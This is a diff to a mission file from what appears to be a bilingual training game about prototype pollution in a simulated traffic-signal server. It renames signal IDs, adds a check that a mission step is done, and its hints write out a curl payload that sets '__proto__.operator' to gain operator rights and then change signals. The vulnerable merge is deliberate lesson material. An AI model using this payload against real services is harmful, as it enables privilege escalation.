@@ -1,3 +1,4 @@
+import { got, sent } from '../steps';
 import { badJson, setPhase } from '../common';
 import { json, notFound, readBody, text } from '../../net/http';
 import type { Mission } from '../types';
@@ -34,7 +35,7 @@ export const prototype: Mission = {
       ru: `Настройки: {{curl -X PATCH -d '{"theme":{"dark":true}}' http://hub.solonets.test/settings}}`,
     },
     { en: 'The function: {{http://hub.solonets.test/merge.js}}', ru: 'Функция: {{http://hub.solonets.test/merge.js}}' },
-    { en: 'Signals: POST {{http://hub.solonets.test/signals/J07}}', ru: 'Светофоры: POST {{http://hub.solonets.test/signals/J07}}' },
+    { en: 'Signals: POST {{http://hub.solonets.test/signals/M-07}}', ru: 'Светофоры: POST {{http://hub.solonets.test/signals/M-07}}' },
   ],
   hints: [
     {
@@ -46,13 +47,18 @@ export const prototype: Mission = {
       ru: 'В прототипе, а он у всех простых объектов общий. Слияние заходит в любой ключ, который ему дали, и {{__proto__}} — тоже ключ.',
     },
     {
-      en: `{{curl -X PATCH -d '{"__proto__":{"operator":true}}' http://hub.solonets.test/settings}} and then {{curl -d '{"phase":"NS"}' http://hub.solonets.test/signals/J07}}`,
-      ru: `{{curl -X PATCH -d '{"__proto__":{"operator":true}}' http://hub.solonets.test/settings}} затем {{curl -d '{"phase":"NS"}' http://hub.solonets.test/signals/J07}}`,
+      en: `{{curl -X PATCH -d '{"__proto__":{"operator":true}}' http://hub.solonets.test/settings}}`,
+      ru: `{{curl -X PATCH -d '{"__proto__":{"operator":true}}' http://hub.solonets.test/settings}}`,
+      done: (a) => sent(/__proto__[^]*operator/)(a) && got(/"saved"/)(a),
+    },
+    {
+      en: `Every object of the server has the field now, your account too: {{curl -d '{"phase":"NS"}' http://hub.solonets.test/signals/M-07}}`,
+      ru: `Теперь это поле есть у каждого объекта на сервере, и у твоей учётной записи тоже: {{curl -d '{"phase":"NS"}' http://hub.solonets.test/signals/M-07}}`,
     },
   ],
-  route: ['N6', 'J07', 'J06', 'J13', 'J12', 'J19', 'J18', 'J17', 'J16', 'J15', 'J22', 'W3'],
+  route: ['N6', 'M-07', 'M-06', 'M-13', 'M-12', 'M-19', 'M-18', 'M-17', 'M-16', 'M-15', 'M-22', 'W3'],
   from: { kind: 'museum', name: { en: 'Maritime club', ru: 'Морской клуб' } },
-  via: [{ after: 'J12', place: { kind: 'petrol', name: { en: 'Petrol', ru: 'Заправка' } } }],
+  via: [{ after: 'M-12', place: { kind: 'petrol', name: { en: 'Petrol', ru: 'Заправка' } } }],
   to: { kind: 'scrapyard', name: { en: 'Breakers', ru: 'Разборка' } },
   seed: 1,
   lesson: {
@@ -122,7 +128,7 @@ function merge(target, source) {
             merge(settings, body);
             return json(200, { saved: settings });
           }
-          const m = /^\/signals\/(J\d\d)$/.exec(req.path);
+          const m = /^\/signals\/(M-\d\d)$/.exec(req.path);
           if (!m) return notFound();
           if (req.method !== 'POST') return json(405, { error: 'use POST {"phase": "NS" | "EW"}' });
           if (!user.operator) return json(403, { error: `user.operator is ${user.operator}` });
